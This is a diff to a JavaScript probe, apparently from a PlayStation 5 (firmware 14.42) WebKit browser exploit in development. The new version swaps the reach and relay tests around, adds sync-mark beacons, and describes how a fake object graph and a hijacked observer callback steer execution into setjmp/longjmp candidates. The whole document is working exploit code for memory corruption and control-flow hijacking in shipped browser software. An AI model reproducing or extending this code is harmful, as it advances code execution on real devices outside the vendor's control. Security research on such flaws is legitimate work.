@@ -1,13 +1,17 @@
-// Probe v8: K1 trigger diagnostics and setjmp/longjmp candidate test (PS5 14.42).
-// Loaded after k1-locate-v7.js and k1-diag-v8.js (attr probe, reachTest,
-// relayTest, triggers k1_fire_attr). Replaces fr_sync_cycle (captures the
-// cycle-5 target FontFace) and fr_scan_got (v6 scan, then k1_run_test).
-// Run 8 showed that the sizeAdjust trigger did not reach the callable (time=0,
-// no crash). v8 logs MEASURE-K1-ATTR, MEASURE-K1-REACH and MEASURE-K1-RELAY
-// before the setjmp test, and sets the observer m_callback to callable exact
-// (not callable - 1). The setjmp/longjmp candidate is NOT confirmed; a wrong
-// candidate can kill the WebProcess, so the last MEASURE-K1-* beacon names
-// the step that ran.
+// Probe v9: K1 trigger diagnostics and setjmp/longjmp candidate test (PS5 14.42).
+// Loaded after k1-locate-v7.js and k1-diag-v8.js (attr probe, sync marks,
+// reachTest, relayTest, triggers k1_fire_attr). Replaces fr_sync_cycle
+// (captures the cycle-5 target FontFace) and fr_scan_got (v6 scan, then
+// k1_run_test). Run 8 (sizeAdjust trigger) gave time=0 and run 9 (v8, time as
+// client deref) stopped after MEASURE-K1-DIAG-GOT, so v9 calls no libc
+// function before the setjmp test: reachTest shows whether the fake client is
+// iterated (client m_refCount at graph+0x28), relayTest shows whether the
+// observer relay and the callable table run (ref(fakeArg) increments a stage
+// word). The graph keeps callable - 1 at graph+0xb0: the WeakPtr built in
+// WeakHashSet::forEach refs the WeakPtrImpl and turns it into callable exact.
+// The setjmp/longjmp candidate is NOT confirmed; a wrong candidate can kill
+// the WebProcess, so a sync mark is sent before each trigger and the last
+// MEASURE-K1-* beacon names the step that ran.
 
 //#region K1 test
 function k1_exec() {
@@ -161,15 +165,17 @@ function k1_exec() {
       'slot=0x2018|time=' + hex64(timeAddr) + '|lib=' + (fr_is_lib_ptr(timeAddr) ? 1 : 0) + '|cycles=' + fr_stage,
     );
     if (!fr_is_lib_ptr(timeAddr)) throw new Error('K1_TIME_GOT');
-    // 5/6. Client reach test and observer relay test (k1-diag-v8.js).
-    const diag = k1_diag_make({ stageView, stageRaw, backing, callable, apTable, timeAddr, vt, cf: fr_cf });
-    let reached = diag.reachTest('display', 'MEASURE-K1-REACH');
-    if (!reached) reached = diag.reachTest('ur', 'MEASURE-K1-REACH-UR');
-    if (!reached && hasSA) reached = diag.reachTest('sa', 'MEASURE-K1-REACH-SA');
+    // 5. Reach probes (no libc call): a hit calls the real client ref() and
+    // moves the fake client m_refCount at graph+0x28 from 0x100 to 0x101/0x102.
+    const diag = k1_diag_make({ stageView, stageRaw, backing, callable, apTable, vt, cf: fr_cf });
     let fireKind = '';
-    if (diag.relayTest('display', callable, 'MEASURE-K1-RELAY') === 1) fireKind = 'display';
-    else if (hasSA && diag.relayTest('sa', callable, 'MEASURE-K1-RELAY-SA') === 1) fireKind = 'sa';
-    if (!fireKind) throw new Error('K1_RELAY_FAIL');
+    if (hasSA && diag.reachTest('sa', 'MEASURE-K1-REACH-SA')) fireKind = 'sa';
+    if (!fireKind && diag.reachTest('display', 'MEASURE-K1-REACH')) fireKind = 'display';
+    if (!fireKind && diag.reachTest('ur', 'MEASURE-K1-REACH-UR')) fireKind = 'ur';
+    fr_log('MEASURE-K1-REACH-SUM', 'reached=' + (fireKind ? 1 : 0) + '|kind=' + (fireKind || 'none') + '|cycles=' + fr_stage);
+    if (!fireKind) throw new Error('K1_REACH_FAIL');
+    // 6. Relay probe: observer -> m_callback -> callable -> ref(fakeArg).
+    if (diag.relayTest(fireKind, 'MEASURE-K1-RELAY') !== 1) throw new Error('K1_RELAY_FAIL');
 
     // 7. setjmp capture through the callable object (m_callback = callable).
     // Do not set target.family here: the packed graph is live at CF+0x58 and a
@@ -178,7 +184,6 @@ function k1_exec() {
     for (let i = 0; i < 0x200; i++) stageRaw[K1_JMPBUF_ORIG + i] = 0;
     fr_ctx[0].setLineDash(K1_FAKE_PROPERTIES);
     k1_pack_graph(stageView, backing, fr_cf + 0xa0, callable);
-    k1_w64(stageView, K1_STAGE_GRAPH + 0xb0, callable);
     k1_w64(stageView, K1_STAGE_K, apTable);
     k1_w64(stageView, K1_STAGE_K + 8, bufAddr);
     k1_w64(stageView, K1_STAGE_K + 16, sjAddr);
@@ -195,11 +200,13 @@ function k1_exec() {
         '|kind=' + fireKind +
         '|cycles=' + fr_stage,
     );
+    k1_sync_mark('K1-SYNC-SJ', 'kind=' + fireKind + '|sj=' + hex64(sjAddr) + '|cycles=' + fr_stage);
     try {
       k1_fire_attr(fireKind);
     } catch (e) {
       fr_log('MEASURE-K1-TRIGGER-ERR', 'phase=sj|' + k1_err_text(e));
     }
+    fr_log('MEASURE-K1-SJ-DONE', 'kind=' + fireKind + '|cycles=' + fr_stage);
     const readSj = () => {
       sjRip = k1_read_stage_qword(stageView, K1_JMPBUF_ORIG);
       sjRbx = k1_read_stage_qword(stageView, K1_JMPBUF_ORIG + 8);
@@ -235,7 +242,6 @@ function k1_exec() {
     // 8. longjmp returns to the captured setjmp site.
     fr_ctx[0].setLineDash(K1_FAKE_PROPERTIES);
     k1_pack_graph(stageView, backing, fr_cf + 0xa0, callable);
-    k1_w64(stageView, K1_STAGE_GRAPH + 0xb0, callable);
     k1_w64(stageView, K1_STAGE_K, apTable);
     k1_w64(stageView, K1_STAGE_K + 8, bufAddr);
     k1_w64(stageView, K1_STAGE_K + 16, ljAddr);
@@ -250,6 +256,7 @@ function k1_exec() {
         '|kind=' + fireKind +
         '|cycles=' + fr_stage,
     );
+    k1_sync_mark('K1-SYNC-LJ', 'kind=' + fireKind + '|lj=' + hex64(ljAddr) + '|cycles=' + fr_stage);
     try {
       k1_fire_attr(fireKind);
       ljReturned = 1;
